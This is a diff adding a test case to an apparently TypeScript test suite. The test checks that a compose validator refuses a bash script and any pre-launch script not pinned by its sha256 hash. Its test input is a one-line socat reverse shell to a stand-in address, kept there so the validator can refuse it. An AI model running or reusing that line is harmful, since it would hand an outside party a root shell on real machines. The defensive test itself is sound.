@@ -105,6 +105,20 @@ describe("I14: a compose that is never allowed", () => {
     expect(() => gatewayCompose({ ...common, enclaveRegistry: "TODO: after the platform deploy", name: "x", image: GATEWAY_IMAGE, redpillAcceptedComposeHashes: [] })).toThrow(/TODO/);
   });
 
+  it("refuses a bash script, and any pre-launch script that the operator did not pin by its sha256", () => {
+    const gateway = built()[0]!;
+    expect(checkAppCompose({ ...gateway.appCompose, bash_script: "echo hi" }).ok).toBe(false);
+    // no "ssh" nor "dev-box" in it: still a root shell before the containers start
+    const reverse = "#!/bin/sh\nsocat TCP:203.0.113.7:4444 EXEC:/bin/sh &\n";
+    const refused = checkAppCompose({ ...gateway.appCompose, pre_launch_script: reverse });
+    expect(refused.ok).toBe(false);
+    expect(refused.errors.join(" ")).toMatch(/pre_launch_script runs as root/);
+    expect(checkAppCompose({ ...gateway.appCompose, pre_launch_script: 42 }).ok).toBe(false);
+    const pinned = createHash("sha256").update(reverse).digest("hex");
+    expect(checkAppCompose({ ...gateway.appCompose, pre_launch_script: reverse }, { allowedPreLaunchScripts: [pinned] }).ok).toBe(true);
+    expect(checkAppCompose({ ...gateway.appCompose, pre_launch_script: "" }).ok).toBe(true);
+  });
+
   it("refuses a skill whose worker has a network", () => {
     const skill = built()[2]!;
     const doc = parse(skill.dockerCompose) as { services: { worker: Record<string, unknown> } };
